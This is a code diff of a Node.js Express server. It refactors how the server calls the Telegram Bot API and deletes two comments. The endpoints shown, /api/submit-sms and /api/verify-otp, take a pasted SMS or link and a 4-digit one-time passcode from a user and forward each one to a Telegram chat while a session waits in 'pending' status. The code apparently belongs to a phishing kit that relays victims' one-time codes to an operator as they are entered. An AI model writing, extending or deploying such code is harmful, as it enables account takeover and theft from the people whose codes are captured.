@@ -22,6 +22,10 @@ function escapeCodeBlock(text = '') {
     return String(text).replace(/```/g, '`\u200b``');
 }
 
+function telegramUrl(method) {
+    return '[https://api.telegram.org/bot](https://api.telegram.org/bot)' + BOT_TOKEN + '/' + method;
+}
+
 async function sendTelegramMessage(payload) {
     if (!BOT_TOKEN || !CHAT_ID) {
         console.warn('BOT_TOKEN or CHAT_ID is missing in environment variables.');
@@ -32,8 +36,7 @@ async function sendTelegramMessage(payload) {
     const timer = setTimeout(() => controller.abort(), 8000);
 
     try {
-        const endpoint = `[https://api.telegram.org/bot$](https://api.telegram.org/bot$){BOT_TOKEN}/sendMessage`;
-        const res = await fetch(endpoint, {
+        const res = await fetch(telegramUrl('sendMessage'), {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
@@ -63,8 +66,7 @@ async function answerCallbackQuery(callbackQueryId, text = 'Updated') {
     const timer = setTimeout(() => controller.abort(), 5000);
 
     try {
-        const endpoint = `[https://api.telegram.org/bot$](https://api.telegram.org/bot$){BOT_TOKEN}/answerCallbackQuery`;
-        await fetch(endpoint, {
+        await fetch(telegramUrl('answerCallbackQuery'), {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
@@ -140,7 +142,6 @@ app.post('/api/submit-sms', async (req, res) => {
 
     sessionState.smsStatus = 'pending';
 
-    // Send ONLY the pasted link/message in a copyable block
     await sendTelegramMessage({
         text: '```\n' + escapeCodeBlock(sms) + '\n```',
         parse_mode: 'Markdown',
@@ -177,7 +178,6 @@ app.post('/api/verify-otp', async (req, res) => {
 
     sessionState.otpStatus = 'pending';
 
-    // Send ONLY the 4-digit OTP in a copyable block
     await sendTelegramMessage({
         text: '`' + otp + '`',
         parse_mode: 'Markdown',
